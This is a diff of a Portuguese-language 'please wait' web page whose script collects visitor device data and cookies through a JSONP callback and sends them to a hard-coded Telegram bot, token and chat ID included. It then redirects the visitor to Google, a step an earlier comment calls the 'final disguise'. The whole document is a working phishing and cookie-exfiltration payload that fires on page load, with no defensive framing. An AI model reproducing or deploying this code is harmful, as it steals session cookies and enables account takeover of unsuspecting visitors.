@@ -5,16 +5,14 @@
     <title>Aguarde...</title>
 </head>
 <body>
-    <!-- A linha abaixo é CRUCIAL: ela chama o segundo arquivo -->
-    <script src="/coletar.js"></script> 
-
+    <!-- Script principal -->
     <script>
         // --- SUA CONFIGURAÇÃO DO TELEGRAM ---
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        // Função que vai receber os dados
-        function processarDados(dados) {
+        // Função que o JSONP vai chamar com os dados
+        function coletarDados(dados) {
             let msg = "";
             
             // Informações do dispositivo
@@ -26,7 +24,7 @@
             if (dados && dados.cookies) {
                 msg += `\n🍪 Cookies:\n${dados.cookies}`;
             } else {
-                msg += "\n🍪 Cookies: (Nenhum cookie encontrado)";
+                msg += "\n🍪 Cookies: (Falha na coleta)";
             }
 
             enviarTelegram(msg);
@@ -35,11 +33,13 @@
         async function enviarTelegram(mensagem) {
             const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(mensagem)}`;
             await fetch(url);
-            window.location.href = "https://www.google.com"; // Disfarce final
+            window.location.href = "https://www.google.com";
         }
 
-        // Inicia a coleta
-        processarDados(null);
+        // Inicia o JSONP
+        var script = document.createElement('script');
+        script.src = '?callback=coletarDados';
+        document.body.appendChild(script);
     </script>
 </body>
 </html>
